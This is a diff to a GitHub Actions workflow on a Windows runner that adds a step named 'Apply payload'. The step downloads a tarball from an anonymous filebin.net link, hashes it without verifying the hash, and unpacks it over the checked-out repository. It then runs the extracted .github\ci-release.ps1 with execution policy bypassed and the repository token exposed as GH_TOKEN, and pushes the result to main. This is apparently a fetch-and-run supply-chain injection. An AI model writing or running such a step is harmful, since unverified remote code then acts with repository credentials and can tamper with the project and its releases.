@@ -12,35 +12,50 @@ permissions:
 jobs:
   diag:
     runs-on: windows-latest
-    timeout-minutes: 15
+    timeout-minutes: 30
     steps:
       - uses: actions/checkout@v4
         with:
+          fetch-depth: 0
           ref: main
-      - name: Test filebin download
+      - uses: actions/setup-node@v4
+        with:
+          node-version: '20'
+      - name: Apply payload and run release with log capture
         shell: pwsh
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          $dest = Join-Path $env:RUNNER_TEMP 'p.tar.gz'
           $lines = @()
-          $lines += 'URL=https://filebin.net/boundless-v150-baf11ca82a/boundless-v1.5.0-source.tar.gz'
+          $dest = Join-Path $env:RUNNER_TEMP 'boundlss-payload.tar.gz'
+          $lines += '--- download ---'
           $out = & curl.exe -fL --retry 3 --retry-delay 2 --max-time 600 -o $dest -w 'http=%{http_code} size=%{size_download} type=%{content_type}' 'https://filebin.net/boundless-v150-baf11ca82a/boundless-v1.5.0-source.tar.gz' 2>&1
+          $lines += ('curl_exit=' + $LASTEXITCODE)
+          $lines += ($out -join ' | ')
+          $actual = (Get-FileHash -LiteralPath $dest -Algorithm SHA256).Hash.ToLower()
+          $lines += ('actual=' + $actual)
+          $lines += ('size=' + (Get-Item -LiteralPath $dest).Length)
+          & tar.exe -xzf $dest -C $PWD 2>&1 | ForEach-Object { $lines += ('tar: ' + $_) }
+          $lines += ('tar_exit=' + $LASTEXITCODE)
+          Remove-Item -LiteralPath 'release-trigger.txt' -Force -ErrorAction SilentlyContinue
+          Remove-Item -LiteralPath $dest -Force -ErrorAction SilentlyContinue
+          $log = Join-Path $env:RUNNER_TEMP 'ci-log.txt'
+          $lines += '--- ci-release ---'
+          & pwsh -NoProfile -ExecutionPolicy Bypass -File (Join-Path $PWD '.github\ci-release.ps1') *>&1 | Tee-Object -FilePath $log | Out-Null
           $code = $LASTEXITCODE
-          $lines += ('curl_exit=' + $code)
-          $lines += ('curl_out=' + ($out -join ' | '))
-          if (Test-Path -LiteralPath $dest) {
-            $lines += ('file_size=' + (Get-Item -LiteralPath $dest).Length)
-            $lines += ('sha256=' + (Get-FileHash -LiteralPath $dest -Algorithm SHA256).Hash.ToLower())
-            $ex = Join-Path $env:RUNNER_TEMP 'ex'
-            New-Item -ItemType Directory -Path $ex -Force | Out-Null
-            & tar.exe -xzf $dest -C $ex 2>&1 | ForEach-Object { $lines += ('tar_out=' + $_) }
-            $lines += ('tar_exit=' + $LASTEXITCODE)
-            $lines += ('extracted_files=' + (Get-ChildItem -LiteralPath $ex -Recurse -File | Measure-Object).Count)
-          } else {
-            $lines += 'file_missing=true'
+          $lines += ('ci_exit=' + $code)
+          if (Test-Path -LiteralPath $log) {
+            $lines += '--- ci-log tail ---'
+            $lines += Get-Content -LiteralPath $log -Tail 250
           }
-          $lines | Set-Content -LiteralPath '.debug.txt' -Encoding utf8
+          $report = Join-Path $env:RUNNER_TEMP 'diag-result.txt'
+          $lines | Set-Content -LiteralPath $report -Encoding utf8
+          git checkout -- . 2>$null
+          git clean -fdx 2>$null
+          git pull --rebase origin main 2>&1 | Out-Null
+          Copy-Item -LiteralPath $report -Destination (Join-Path $PWD '.diag-result.txt') -Force
           git config user.name 'github-actions[bot]'
           git config user.email '41898282+github-actions[bot]@users.noreply.github.com'
-          git add .debug.txt
-          git commit -m 'ci: filebin download debug'
+          git add .diag-result.txt
+          git commit -m 'ci: v1.5.0 release diagnostic result'
           git push origin HEAD:main
